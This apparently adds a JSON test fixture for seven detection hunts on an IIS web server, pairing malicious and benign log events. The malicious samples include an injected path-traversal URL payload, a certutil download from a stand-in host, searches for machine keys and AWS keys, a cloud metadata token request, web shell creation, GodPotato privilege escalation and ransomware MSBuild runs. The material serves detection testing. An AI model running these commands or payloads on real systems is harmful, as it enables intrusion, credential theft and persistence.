@@ -1,0 +1,516 @@
+{
+ "H1": {
+  "hit": [
+   {
+    "name": "exploit path with the compiler breakout and WinSxS traversal",
+    "events": [
+     {
+      "_index": "logs-iis.access-*",
+      "host.name": "web01",
+      "source.ip": "198.51.100.20",
+      "http.request.method": "GET",
+      "url.path": "/:\u201d,1)\u2028Shared+Sub+New()+HttpContext.Current.Response.Write(\"ok\")+End+Sub+Sub+R(__ctrl)+#Const+P=1+#EndIf/(X(A))/.../.../.../.../.../.../.../Windows/WinSxS/amd64_aspnet_webadmin_b03f5f7f11d50a3a_4.0.15805.0_none/default.aspx",
+      "url.original": "/:\u201d,1)\u2028Shared+Sub+New()+HttpContext.Current.Response.Write(\"ok\")+End+Sub+Sub+R(__ctrl)+#Const+P=1+#EndIf/(X(A))/.../.../.../.../.../.../.../Windows/WinSxS/amd64_aspnet_webadmin_b03f5f7f11d50a3a_4.0.15805.0_none/default.aspx",
+      "http.response.status_code": 500,
+      "user_agent.original": "Mozilla/5.0"
+     }
+    ]
+   },
+   {
+    "name": "public proof of concept user agent",
+    "events": [
+     {
+      "_index": "logs-iis.access-*",
+      "host.name": "web01",
+      "source.ip": "198.51.100.21",
+      "http.request.method": "GET",
+      "url.path": "/",
+      "url.original": "/",
+      "http.response.status_code": 404,
+      "user_agent.original": "nemesiis-cve-2026-142748-poc"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "normal pages and a cookieless session",
+    "events": [
+     {
+      "_index": "logs-iis.access-*",
+      "host.name": "web01",
+      "source.ip": "10.1.1.5",
+      "http.request.method": "GET",
+      "url.path": "/Default.aspx",
+      "url.original": "/Default.aspx",
+      "http.response.status_code": 200,
+      "user_agent.original": "Mozilla/5.0"
+     },
+     {
+      "_index": "logs-iis.access-*",
+      "host.name": "web01",
+      "source.ip": "10.1.1.5",
+      "http.request.method": "GET",
+      "url.path": "/(S(abcdef123456))/orders/list.aspx",
+      "url.original": "/(S(abcdef123456))/orders/list.aspx",
+      "http.response.status_code": 200,
+      "user_agent.original": "Mozilla/5.0"
+     },
+     {
+      "_index": "logs-iis.access-*",
+      "host.name": "web01",
+      "source.ip": "10.1.1.5",
+      "http.request.method": "GET",
+      "url.path": "/reports/o_report.txt",
+      "url.original": "/reports/o_report.txt",
+      "http.response.status_code": 200,
+      "user_agent.original": "Mozilla/5.0"
+     }
+    ]
+   }
+  ]
+ },
+ "H2": {
+  "hit": [
+   {
+    "name": "short-name probe for web.config, then a 206",
+    "events": [
+     {
+      "_index": "logs-iis.access-*",
+      "host.name": "web01",
+      "source.ip": "198.51.100.30",
+      "http.request.method": "GET",
+      "url.path": "/WEB~1.CON",
+      "url.original": "/WEB~1.CON",
+      "http.response.status_code": 404,
+      "user_agent.original": "Mozilla/5.0",
+      "@timestamp": -30,
+      "http.version": "2.0"
+     },
+     {
+      "_index": "logs-iis.access-*",
+      "host.name": "web01",
+      "source.ip": "198.51.100.30",
+      "http.request.method": "GET",
+      "url.path": "/images/vehicle.png",
+      "url.original": "/images/vehicle.png",
+      "http.response.status_code": 206,
+      "user_agent.original": "Mozilla/5.0",
+      "@timestamp": -30,
+      "http.version": "2.0"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "video seeking and a missing icon",
+    "events": [
+     {
+      "_index": "logs-iis.access-*",
+      "host.name": "web01",
+      "source.ip": "10.1.1.6",
+      "http.request.method": "GET",
+      "url.path": "/media/intro.mp4",
+      "url.original": "/media/intro.mp4",
+      "http.response.status_code": 206,
+      "user_agent.original": "Mozilla/5.0"
+     },
+     {
+      "_index": "logs-iis.access-*",
+      "host.name": "web01",
+      "source.ip": "10.1.1.6",
+      "http.request.method": "GET",
+      "url.path": "/media/intro.mp4",
+      "url.original": "/media/intro.mp4",
+      "http.response.status_code": 206,
+      "user_agent.original": "Mozilla/5.0"
+     },
+     {
+      "_index": "logs-iis.access-*",
+      "host.name": "web01",
+      "source.ip": "10.1.1.7",
+      "http.request.method": "GET",
+      "url.path": "/favicon.ico",
+      "url.original": "/favicon.ico",
+      "http.response.status_code": 404,
+      "user_agent.original": "Mozilla/5.0"
+     }
+    ]
+   }
+  ]
+ },
+ "H3": {
+  "hit": [
+   {
+    "name": "exploit wrapper with marker",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "web01",
+      "user.name": "IIS APPPOOL\\DefaultAppPool",
+      "process.parent.name": "w3wp.exe",
+      "process.parent.executable": "C:\\Windows\\System32\\inetsrv\\w3wp.exe",
+      "process.name": "cmd.exe",
+      "process.executable": "C:\\Windows\\System32\\cmd.exe",
+      "process.command_line": "cmd /c (whoami) > %TEMP%\\o 2> %TEMP%\\e & echo NEMESIIS-END>>%TEMP%\\o"
+     }
+    ]
+   },
+   {
+    "name": "MSBuild under the worker",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "web01",
+      "user.name": "NT AUTHORITY\\SYSTEM",
+      "process.parent.name": "w3wp.exe",
+      "process.parent.executable": "C:\\Windows\\System32\\inetsrv\\w3wp.exe",
+      "process.name": "MSBuild.exe",
+      "process.executable": "C:\\Windows\\System32\\MSBuild.exe",
+      "process.command_line": "MSBuild.exe /nologo /v:q C:\\ProgramData\\x\\p.xml"
+     }
+    ]
+   },
+   {
+    "name": "certutil download",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "web01",
+      "user.name": "IIS APPPOOL\\DefaultAppPool",
+      "process.parent.name": "w3wp.exe",
+      "process.parent.executable": "C:\\Windows\\System32\\inetsrv\\w3wp.exe",
+      "process.name": "certutil.exe",
+      "process.executable": "C:\\Windows\\System32\\certutil.exe",
+      "process.command_line": "certutil -urlcache -f http://example.test/install-1.bat C:\\Windows\\Temp\\i.bat"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "normal page compiles",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "web01",
+      "user.name": "IIS APPPOOL\\DefaultAppPool",
+      "process.parent.name": "w3wp.exe",
+      "process.parent.executable": "C:\\Windows\\System32\\inetsrv\\w3wp.exe",
+      "process.name": "vbc.exe",
+      "process.executable": "C:\\Windows\\System32\\vbc.exe",
+      "process.command_line": "\"C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\vbc.exe\" /noconfig @\"C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\Temporary ASP.NET Files\\root\\a1\\b2\\x.cmdline\""
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "web01",
+      "user.name": "IIS APPPOOL\\DefaultAppPool",
+      "process.parent.name": "w3wp.exe",
+      "process.parent.executable": "C:\\Windows\\System32\\inetsrv\\w3wp.exe",
+      "process.name": "csc.exe",
+      "process.executable": "C:\\Windows\\System32\\csc.exe",
+      "process.command_line": "\"C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe\" /noconfig @\"C:\\Windows\\Temp\\y.cmdline\""
+     }
+    ]
+   }
+  ]
+ },
+ "H4": {
+  "hit": [
+   {
+    "name": "findstr for machine keys",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "web01",
+      "user.name": "IIS APPPOOL\\DefaultAppPool",
+      "process.parent.name": "cmd.exe",
+      "process.parent.executable": "C:\\Windows\\System32\\cmd.exe",
+      "process.name": "findstr.exe",
+      "process.executable": "C:\\Windows\\System32\\findstr.exe",
+      "process.command_line": "findstr /si /i /m \"connectionString AWS_ACCESS_KEY_ID machineKey DecryptionKey\" C:\\inetpub\\wwwroot\\*"
+     }
+    ]
+   },
+   {
+    "name": "machine key read by reflection",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "web01",
+      "user.name": "IIS APPPOOL\\DefaultAppPool",
+      "process.parent.name": "cmd.exe",
+      "process.parent.executable": "C:\\Windows\\System32\\cmd.exe",
+      "process.name": "powershell.exe",
+      "process.executable": "C:\\Windows\\System32\\powershell.exe",
+      "process.command_line": "powershell -nop -c \"Add-Type -AssemblyName System.Web; $k=[System.Web.Configuration.WebConfigurationManager]::GetSection('system.web/machineKey'); $t=$k.GetType().GetProperty('ValidationKeyInternal')\""
+     }
+    ]
+   },
+   {
+    "name": "cloud metadata token request",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "web01",
+      "user.name": "IIS APPPOOL\\DefaultAppPool",
+      "process.parent.name": "w3wp.exe",
+      "process.parent.executable": "C:\\Windows\\System32\\inetsrv\\w3wp.exe",
+      "process.name": "curl.exe",
+      "process.executable": "C:\\Windows\\System32\\curl.exe",
+      "process.command_line": "curl.exe -s -X PUT 169.254.169.254/latest/api/token"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "admin log search and framework check",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "web01",
+      "user.name": "CORP\\admin",
+      "process.parent.name": "explorer.exe",
+      "process.parent.executable": "C:\\Windows\\System32\\explorer.exe",
+      "process.name": "findstr.exe",
+      "process.executable": "C:\\Windows\\System32\\findstr.exe",
+      "process.command_line": "findstr /i error C:\\inetpub\\logs\\LogFiles\\W3SVC1\\u_ex261201.log"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "web01",
+      "user.name": "CORP\\admin",
+      "process.parent.name": "explorer.exe",
+      "process.parent.executable": "C:\\Windows\\System32\\explorer.exe",
+      "process.name": "reg.exe",
+      "process.executable": "C:\\Windows\\System32\\reg.exe",
+      "process.command_line": "reg query \"HKLM\\SOFTWARE\\Microsoft\\NET Framework Setup\\NDP\\v4\\Full\" /v Release"
+     }
+    ]
+   }
+  ]
+ },
+ "H5": {
+  "hit": [
+   {
+    "name": "keyed web shell in aspnet_client",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "web01",
+      "event.action": "creation",
+      "file.path": "C:\\inetpub\\wwwroot\\aspnet_client\\_vti_a1b2c3.aspx",
+      "file.name": "_vti_a1b2c3.aspx",
+      "process.name": "w3wp.exe",
+      "process.executable": "C:\\Windows\\System32\\inetsrv\\w3wp.exe",
+      "file.extension": "aspx"
+     }
+    ]
+   },
+   {
+    "name": "page written by certutil",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "web01",
+      "event.action": "creation",
+      "file.path": "C:\\inetpub\\wwwroot\\wqk3m9x2z.aspx",
+      "file.name": "wqk3m9x2z.aspx",
+      "process.name": "certutil.exe",
+      "process.executable": "C:\\Windows\\System32\\certutil.exe",
+      "file.extension": "aspx"
+     }
+    ]
+   },
+   {
+    "name": "Sorry ransomware project file",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "web01",
+      "event.action": "creation",
+      "file.path": "C:\\ProgramData\\DeviceHealth_4fa56c1087\\project.xml",
+      "file.name": "project.xml",
+      "process.name": "w3wp.exe",
+      "process.executable": "C:\\Windows\\System32\\inetsrv\\w3wp.exe",
+      "file.extension": "xml"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "deployment and normal compile output",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "web01",
+      "event.action": "creation",
+      "file.path": "C:\\inetpub\\wwwroot\\shop\\Default.aspx",
+      "file.name": "Default.aspx",
+      "process.name": "msdeploy.exe",
+      "process.executable": "C:\\Windows\\System32\\msdeploy.exe",
+      "file.extension": "aspx"
+     },
+     {
+      "_index": "logs-endpoint.events.file-*",
+      "host.name": "web01",
+      "event.action": "creation",
+      "file.path": "C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\Temporary ASP.NET Files\\root\\a1\\b2\\App_Web_default.aspx.1d048950.dll",
+      "file.name": "App_Web_default.aspx.1d048950.dll",
+      "process.name": "w3wp.exe",
+      "process.executable": "C:\\Windows\\System32\\inetsrv\\w3wp.exe",
+      "file.extension": "dll"
+     }
+    ]
+   }
+  ]
+ },
+ "H6": {
+  "hit": [
+   {
+    "name": "WinHost scheduled task",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "web01",
+      "user.name": "NT AUTHORITY\\SYSTEM",
+      "process.parent.name": "agent.exe",
+      "process.parent.executable": "C:\\Windows\\System32\\agent.exe",
+      "process.name": "schtasks.exe",
+      "process.executable": "C:\\Windows\\System32\\schtasks.exe",
+      "process.command_line": "schtasks /create /tn WinHostUpdate /tr C:\\ProgramData\\WinHost\\winhost.exe /sc onstart /ru SYSTEM /f"
+     }
+    ]
+   },
+   {
+    "name": "GodPotato",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "web01",
+      "user.name": "IIS APPPOOL\\DefaultAppPool",
+      "process.parent.name": "cmd.exe",
+      "process.parent.executable": "C:\\Windows\\System32\\cmd.exe",
+      "process.name": "gp.exe",
+      "process.executable": "C:\\Windows\\System32\\gp.exe",
+      "process.command_line": "C:\\Windows\\Temp\\gp.exe -cmd \"cmd /c whoami\" GodPotato"
+     }
+    ]
+   },
+   {
+    "name": "Sorry ransomware MSBuild run",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "web01",
+      "user.name": "NT AUTHORITY\\SYSTEM",
+      "process.parent.name": "svchost.exe",
+      "process.parent.executable": "C:\\Windows\\System32\\svchost.exe",
+      "process.name": "MSBuild.exe",
+      "process.executable": "C:\\Windows\\System32\\MSBuild.exe",
+      "process.command_line": "\"C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\MSBuild.exe\" /nologo /v:q /nr:false /m:1 \"C:\\ProgramData\\DeviceHealth_4fa56c1087\\project.xml\""
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "Edge updater task and a domain user lookup",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "web01",
+      "user.name": "NT AUTHORITY\\SYSTEM",
+      "process.parent.name": "setup.exe",
+      "process.parent.executable": "C:\\Windows\\System32\\setup.exe",
+      "process.name": "schtasks.exe",
+      "process.executable": "C:\\Windows\\System32\\schtasks.exe",
+      "process.command_line": "schtasks /create /tn MicrosoftEdgeUpdateTaskMachineCore /xml C:\\Temp\\core.xml /f"
+     },
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "web01",
+      "user.name": "CORP\\admin",
+      "process.parent.name": "cmd.exe",
+      "process.parent.executable": "C:\\Windows\\System32\\cmd.exe",
+      "process.name": "net.exe",
+      "process.executable": "C:\\Windows\\System32\\net.exe",
+      "process.command_line": "net user bob /domain"
+     }
+    ]
+   }
+  ]
+ },
+ "H7": {
+  "hit": [
+   {
+    "name": "connection to a payload server",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.network-*",
+      "host.name": "web01",
+      "source.ip": "10.1.1.20",
+      "destination.ip": "@refang:132.243.175[.]158",
+      "destination.port": 8008
+     }
+    ]
+   },
+   {
+    "name": "lookup of a worm domain",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.network-*",
+      "host.name": "web01",
+      "dns.question.name": "@refang:i.jiancai008[.]com"
+     }
+    ]
+   },
+   {
+    "name": "request from a listed exploit source",
+    "events": [
+     {
+      "_index": "logs-iis.access-*",
+      "host.name": "web01",
+      "source.ip": "@refang:185.177.72[.]45",
+      "http.request.method": "GET",
+      "url.path": "/",
+      "url.original": "/",
+      "http.response.status_code": 404,
+      "user_agent.original": "Mozilla/5.0"
+     }
+    ]
+   },
+   {
+    "name": "WinHost miner by hash",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.process-*",
+      "host.name": "web01",
+      "process.hash.sha256": "b97191ad4bdd5a681304d037e1d09870dca0a82a7c35f98cdc69b3b53c770410"
+     }
+    ]
+   }
+  ],
+  "miss": [
+   {
+    "name": "near miss address and domain",
+    "events": [
+     {
+      "_index": "logs-endpoint.events.network-*",
+      "host.name": "web01",
+      "source.ip": "10.1.1.20",
+      "destination.ip": "@refang:132.243.175[.]15"
+     },
+     {
+      "_index": "logs-endpoint.events.network-*",
+      "host.name": "web01",
+      "dns.question.name": "jiancai008.example.test"
+     }
+    ]
+   }
+  ]
+ }
+}
